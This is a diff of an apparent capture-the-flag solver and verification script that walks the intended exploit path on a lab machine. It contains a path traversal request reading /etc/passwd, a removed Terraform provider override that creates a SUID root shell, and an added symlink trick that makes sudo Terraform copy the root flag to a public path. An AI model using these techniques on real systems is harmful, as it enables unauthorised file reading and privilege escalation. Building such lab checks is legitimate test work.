@@ -89,7 +89,7 @@ def main():
             "normal example download returns the actual example file")
 
     passwd = requests.get(
-        BASE + "/api/download", params={"example": "../../../etc/passwd"},
+        BASE + "/api/download", params={"example": "../../../../../../etc/passwd"},
         headers=BYPASS, timeout=10
     )
     require(passwd.status_code == 200 and "www-data" in passwd.text,
@@ -134,38 +134,26 @@ def main():
     require(denied_root != 0 and "Permission denied" in (denied_output + denied_error),
             "ordinary jeremy account cannot directly read the Root Flag")
 
-    override = (
-        "cat > /home/jeremy/.terraformrc <<'TFR'\n"
-        "provider_installation {\n"
-        '  dev_overrides {\n    "previous.test/terraform/examples" = "/home/jeremy/.cache"\n  }\n'
-        "  direct {}\n}\nTFR\n"
-        "cat > /home/jeremy/.cache/terraform-provider-examples <<'SH'\n"
-        "#!/bin/sh\n"
-        "cp /bin/bash /home/jeremy/.cache/previous-root\n"
-        "chown root:root /home/jeremy/.cache/previous-root\n"
-        "chmod 4755 /home/jeremy/.cache/previous-root\n"
-        "SH\n"
-        "chmod 0755 /home/jeremy/.cache/terraform-provider-examples"
+    setup_command = (
+        "mkdir -p /dev/shm/root/examples && "
+        "ln -sfn /root/root.txt /dev/shm/root/examples/hello-world.ts"
     )
-    setup_status, _, setup_error = ssh_command(client, override)
-    require(setup_status == 0, "jeremy can alter the Terraform CLI provider override and install a local provider executable")
+    setup_status, _, _ = ssh_command(client, setup_command)
+    require(setup_status == 0, "jeremy can create a symlink satisfying the Terraform path validation")
 
     terraform_status, terraform_output, terraform_error = ssh_command(
         client,
-        "sudo -k; sudo -S -p '' /usr/bin/terraform -chdir=/opt/examples apply -input=false",
-        input_text=PASSWORD + "\n",
+        "sudo -k; TF_VAR_source_path=/dev/shm/root/examples/hello-world.ts "
+        "sudo -S -p '' /usr/bin/terraform -chdir=/opt/examples apply",
+        input_text=PASSWORD + "\nyes\n",
         pty=True,
     )
-    require(terraform_status != 0 or "Apply complete" in terraform_output + terraform_error,
-            "sudo Terraform invokes the provider selected by jeremy's preserved HOME configuration")
+    require(terraform_status == 0 and "Apply complete" in terraform_output + terraform_error,
+            "sudo Terraform applies the real Provider with the symlinked source path")
 
-    suid_status, suid_output, suid_error = ssh_command(
-        client,
-        "test -u /home/jeremy/.cache/previous-root && "
-        "/home/jeremy/.cache/previous-root -p -c 'test "$(id -u)" = 0 && cat /root/root.txt'",
-    )
-    require(suid_status == 0 and suid_output.strip() == EXPECTED["root"],
-            "Terraform provider override creates a real SUID-root boundary and yields Root Flag")
+    root_response = requests.get(BASE + "/examples/hello-world.ts", timeout=10)
+    require(root_response.status_code == 200 and root_response.text.strip() == EXPECTED["root"],
+            "real Terraform Provider copies the protected Root Flag into the public examples path")
     client.close()
     print("PASS: Previous four-stage real player path and all four immutable Flags verified")
 
